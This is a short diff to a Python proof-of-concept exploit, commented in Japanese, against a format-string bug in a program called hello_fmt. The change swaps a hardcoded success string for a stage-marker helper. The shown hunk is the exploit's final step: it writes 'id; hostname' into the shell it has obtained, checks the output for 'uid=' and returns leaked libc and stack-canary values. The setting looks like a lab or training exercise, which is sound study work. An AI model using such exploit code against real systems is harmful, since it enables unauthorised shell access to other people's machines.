@@ -1,5 +1,7 @@
 """exploit_fmt.py の段階。"""
 from .common import *  # noqa: F401,F403
+
+from . import marker as stage_marker
 # -*- coding: utf-8 -*-
 """
 hello_fmt (printf(buf) の書式文字列バグ) に対する PoC。
@@ -84,12 +86,12 @@ def attempt(libc):
     time.sleep(0.3)
 
     # --- 4) 対話シェルへコマンド送出(スペース可) ---
-    os.write(m, b"id; hostname; echo PWNED_FULL_MITIGATION\n")
+    os.write(m, f"id; hostname; echo {stage_marker(5)}\n".encode())
     time.sleep(0.4)
     out = read_for(m, 0.6)
     p.kill(); os.close(m); os.close(s)
 
-    if b"PWNED_FULL_MITIGATION" in out or b"uid=" in out:
+    if stage_marker(5).encode() in out or b"uid=" in out:
         return (libc.address, canary, out), None
     return None, "no shell"
 
